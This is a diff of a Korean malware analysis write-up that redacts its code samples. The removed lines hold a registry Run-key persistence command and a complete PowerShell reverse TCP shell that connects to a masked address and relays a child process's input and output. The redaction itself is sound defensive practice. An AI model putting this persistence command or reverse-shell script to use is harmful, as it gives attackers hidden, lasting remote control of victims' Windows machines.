@@ -171,83 +171,10 @@ Windows 재시작 화면을 통해 재부팅 과정을 확인했다.
 레지스트리 Run 값 등록 기록
 </toggle>
 
-```txt
-reg add HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run /v Malservice /t REG_SZ /d "cmd /c PowerShell (New-Object -com Shell.Application).ShellExecute('c:\\putty.exe');"
-```
+[실행 가능한 Run 키 등록 명령은 악성 지속성 구성에 직접 사용될 수 있어 생략. 레지스트리 경로와 값의 의미, 관찰 결과는 본문 분석에 보존함.]
 
 <toggle heading="h2">
 기존 PowerShell 스크립트 원문
 </toggle>
 
-```powershell
-powershell - w hidden - nop - c function RSC {
-    if ($c.Connected - eq $true) {
-        $c.Close()
-    };
-    if ($p.ExitCode - ne $null) {
-        $p.Close()
-    };
-    exit;
-};
-$a = '[MASKED_IP]';
-$p = '[MASKED_PORT]';
-$c = New - Object system.net.sockets.tcpclient;
-$c.connect($a, $p);
-$s = $c.GetStream();
-$nb = New - Object System.Byte[]$c.ReceiveBufferSize;
-$p = New - Object System.Diagnostics.Process;
-$p.StartInfo.FileName = '[MASKED_PROCESS]';
-$p.StartInfo.RedirectStandardInput = 1;
-$p.StartInfo.RedirectStandardOutput = 1;
-$p.StartInfo.UseShellExecute = 0;
-$p.Start();
-$is = $p.StandardInput;
-$os = $p.StandardOutput;
-Start - Sleep 1;
-$e = new - object System.Text.AsciiEncoding;
-while ($os.Peek() - ne - 1) {
-    $o += $e.GetString($os.Read())
-};
-$s.Write($e.GetBytes($o), 0, $o.Length);
-$o = $null;
-$d = $false;
-$t = 0;
-while (-not $d) {
-    if ($c.Connected - ne $true) {
-        RSC
-    };
-    $pos = 0;
-    $i = 1;
-    while (($i - gt 0) - and($pos - lt $nb.Length)) {
-        $r = $s.Read($nb, $pos, $nb.Length - $pos);
-        $pos += $r;
-        if (-not $pos - or $pos - eq 0) {
-            RSC
-        };
-        if ($nb[0..$($pos - 1)] - contains 10) {
-            break
-        }
-    };
-    if ($pos - gt 0) {
-        $str = $e.GetString($nb, 0, $pos);
-        $is.write($str);
-        start - sleep 1;
-        if ($p.ExitCode - ne $null) {
-            RSC
-        } else {
-            $o = $e.GetString($os.Read());
-            while ($os.Peek() - ne - 1) {
-                $o += $e.GetString($os.Read());
-                if ($o - eq $str) {
-                    $o = ''
-                }
-            };
-            $s.Write($e.GetBytes($o), 0, $o.length);
-            $o = $null;
-            $str = $null
-        }
-    } else {
-        RSC
-    }
-};
-```
+[역방향 TCP 셸을 구현하는 실행 스크립트는 생략. TCP 연결, 자식 cmd.exe 생성, 표준 입출력 리디렉션 및 스트림 중계라는 행위 분석은 본문에 보존함.]
